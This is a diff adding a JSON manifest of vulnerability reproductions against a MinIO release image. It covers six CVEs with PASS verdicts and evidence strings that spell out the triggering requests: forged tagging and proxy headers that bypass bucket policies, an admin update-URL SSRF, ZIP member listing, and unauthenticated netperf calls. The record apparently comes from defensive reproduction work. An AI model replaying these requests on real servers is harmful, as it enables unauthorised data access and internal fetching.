@@ -1,0 +1,114 @@
+{
+  "schema": 1,
+  "software": "minio",
+  "version": "RELEASE.2025-10-15T17-29-55Z",
+  "image": {
+    "tag": "minio:release.2025-10-15-w031",
+    "digest": "sha256:8fe17dff6282a71cb643244d84b3dbbc96882fd513e6d409fa94cf5cc7cec12d",
+    "role": "repro",
+    "tar_sha256": "3d3977a3c4a76f839e1a56c2f3728ddd7bf8bc96c9e6e8291f55a1c46a6fc43b",
+    "tar_bytes": 118110720,
+    "slimming": {
+      "profile": "repro-rebuild",
+      "before_bytes": 293539893,
+      "after_bytes": 117799583,
+      "methods": [
+        "slim-base-alpine",
+        "drop-copy-up-layer",
+        "clean-apk-cache-docs"
+      ],
+      "verified_digest": "sha256:8fe17dff6282a71cb643244d84b3dbbc96882fd513e6d409fa94cf5cc7cec12d"
+    }
+  },
+  "cves": [
+    {
+      "id": "CVE-2026-55813",
+      "title": "CVE-2026-55813 —— MinIO RELEASE.2025-10-15T17-29-55Z 对象读取的 s3:ExistingObjectTag 条件按客户端 X-Amz-Tagging 头求值（复现报告）",
+      "verdict": "PASS",
+      "evidence": "anonymous GET /w031-55813/untagged.txt (object has no stored tags) with header X-Amz-Tagging: owner=trusted -> HTTP 200 returning object body; bucket policy allows s3:GetObject only if s3:ExistingObjectTag/owner=trusted; controls: no header -> 403, header owner=attacker -> 403, stored-trusted object -> 200, stored-untrusted object with forged header -> 403; HEAD with forged header -> 200 (nonce=RV-9b3a8a0a973aaa5fbadc555f)",
+      "poc": "poc/cve-2026-55813.py",
+      "report": "REPORT-CVE-2026-55813.md",
+      "verified_on": "sha256:8fe17dff6282a71cb643244d84b3dbbc96882fd513e6d409fa94cf5cc7cec12d",
+      "verified_at": "2026-12-27T22:08:32Z",
+      "nonce": "RV-9b3a8a0a973aaa5fbadc555f",
+      "pcap": "evidence/CVE-2026-55813.pcap",
+      "pcap_sha256": "5303abaee35a9bfe4580938273a5c1d0410eea5c17741933a1be9882838de9c0",
+      "pcap_packets": 152
+    },
+    {
+      "id": "CVE-2026-55821",
+      "verdict": "PASS",
+      "evidence": "anonymous PUT /w031-55821/doc.txt?tagging with payload owner=trusted -> HTTP 200 while stored tag was owner=untrusted (bucket policy requires s3:ExistingObjectTag/owner=trusted); control payload owner=attacker -> 403 AccessDenied, anonymous GetObject -> 403; stored tags rewritten to owner=trusted (nonce=RV-58ff185da3aafed04aaa3cf6)",
+      "verified_on": "sha256:8fe17dff6282a71cb643244d84b3dbbc96882fd513e6d409fa94cf5cc7cec12d",
+      "verified_at": "2026-12-27T22:12:38Z",
+      "nonce": "RV-58ff185da3aafed04aaa3cf6",
+      "poc": "poc/cve-2026-55821.py",
+      "title": "CVE-2026-55821 —— MinIO RELEASE.2025-10-15T17-29-55Z PutObjectTagging 的 s3:ExistingObjectTag 条件按请求 payload 评估（复现报告）",
+      "discovered_from": "CVE-2026-55813",
+      "report": "REPORT-CVE-2026-55821.md",
+      "pcap": "evidence/CVE-2026-55821.pcap",
+      "pcap_sha256": "48e7d5a56139e25a34405f8806b3574e1e1c42543620fddf6e9dbec9d3a475b4",
+      "pcap_packets": 90
+    },
+    {
+      "id": "CVE-2026-55820",
+      "verdict": "PASS",
+      "evidence": "anonymous GET /w031-55820/secret.txt with bucket policy aws:SourceIp=203.0.113.7/32: no header -> 403, X-Forwarded-For 198.51.100.9 -> 403, but X-Forwarded-For/X-Real-IP/Forwarded=203.0.113.7 -> 200 with object body (nonce=RV-93dcc221a159020f350ea4ea)",
+      "verified_on": "sha256:8fe17dff6282a71cb643244d84b3dbbc96882fd513e6d409fa94cf5cc7cec12d",
+      "verified_at": "2026-12-27T22:12:38Z",
+      "nonce": "RV-93dcc221a159020f350ea4ea",
+      "poc": "poc/cve-2026-55820.py",
+      "title": "CVE-2026-55820 —— MinIO RELEASE.2025-10-15T17-29-55Z aws:SourceIp 条件信任客户端伪造的代理头（复现报告）",
+      "discovered_from": "CVE-2026-55813",
+      "report": "REPORT-CVE-2026-55820.md",
+      "pcap": "evidence/CVE-2026-55820.pcap",
+      "pcap_sha256": "a56d6de173a1ec4cfd72d852a9567e1249fbc76bb22f75d9629a64285d67cf50",
+      "pcap_packets": 85
+    },
+    {
+      "id": "CVE-2026-55819",
+      "verdict": "PASS",
+      "evidence": "admin POST /minio/admin/v3/update?updateURL=http://127.0.0.1:9000/w031-55819/ssrf-marker.txt -> HTTP 500: MinIO fetched the container-internal URL (host 127.0.0.1:9000 is closed to the caller) and returned the fetched body in the error Message (marker with nonce=RV-514f9d427dfbd6e33bed7c36); anonymous call -> 403 AccessDenied",
+      "verified_on": "sha256:8fe17dff6282a71cb643244d84b3dbbc96882fd513e6d409fa94cf5cc7cec12d",
+      "verified_at": "2026-12-27T22:12:39Z",
+      "nonce": "RV-514f9d427dfbd6e33bed7c36",
+      "poc": "poc/cve-2026-55819.py",
+      "title": "CVE-2026-55819 —— MinIO RELEASE.2025-10-15T17-29-55Z 管理端 server-update SSRF（任意目的地抓取并回显响应体）（复现报告）",
+      "discovered_from": "CVE-2026-55813",
+      "report": "REPORT-CVE-2026-55819.md",
+      "pcap": "evidence/CVE-2026-55819.pcap",
+      "pcap_sha256": "fbe7ddc532c7135fb2fda336002a8e64b3f00ff9f0bf5812735670b2e0774567",
+      "pcap_packets": 74
+    },
+    {
+      "id": "CVE-2026-55816",
+      "verdict": "PASS",
+      "evidence": "bucket policy grants only s3:ListBucket; anonymous GET archive.zip -> 403 AccessDenied; anonymous ListObjectsV2 prefix=archive.zip/ with header x-minio-extract: true -> HTTP 200 listing member archive.zip/secret/plan.txt (uncompressed size present, contents not returned) (nonce=RV-2be4e4f5754526efbceace3e)",
+      "verified_on": "sha256:8fe17dff6282a71cb643244d84b3dbbc96882fd513e6d409fa94cf5cc7cec12d",
+      "verified_at": "2026-12-27T22:12:39Z",
+      "nonce": "RV-2be4e4f5754526efbceace3e",
+      "poc": "poc/cve-2026-55816.py",
+      "title": "CVE-2026-55816 —— MinIO RELEASE.2025-10-15T17-29-55Z ZIP 归档成员列举不校验 s3:GetObject（复现报告）",
+      "discovered_from": "CVE-2026-55813",
+      "report": "REPORT-CVE-2026-55816.md",
+      "pcap": "evidence/CVE-2026-55816.pcap",
+      "pcap_sha256": "46d2107e4f26edd5715b6ef8c6c08dad561cbaa306bfeb246ba1b0a4ce84f14d",
+      "pcap_packets": 74
+    },
+    {
+      "id": "CVE-2026-55815",
+      "verdict": "PASS",
+      "evidence": "unauthenticated POST devnull with 512KiB body -> 204; unauthenticated POST netperf?duration=10s -> HTTP 500 InternalError (siteNetperf entered, panicked division by zero with 0 replication sites) while anonymous admin /info -> 403 AccessDenied; server stays healthy (nonce=RV-f3a56ca7cf12742d250d580f)",
+      "verified_on": "sha256:8fe17dff6282a71cb643244d84b3dbbc96882fd513e6d409fa94cf5cc7cec12d",
+      "verified_at": "2026-12-27T22:12:39Z",
+      "nonce": "RV-f3a56ca7cf12742d250d580f",
+      "poc": "poc/cve-2026-55815.py",
+      "title": "CVE-2026-55815 —— MinIO RELEASE.2025-10-15T17-29-55Z site-replication devnull / netperf 管理端点无认证（复现报告）",
+      "discovered_from": "CVE-2026-55813",
+      "report": "REPORT-CVE-2026-55815.md",
+      "pcap": "evidence/CVE-2026-55815.pcap",
+      "pcap_sha256": "c3a14979936ed5fdd535902ef62531e16415848459622681abff649924c90bba",
+      "pcap_packets": 74
+    }
+  ]
+}
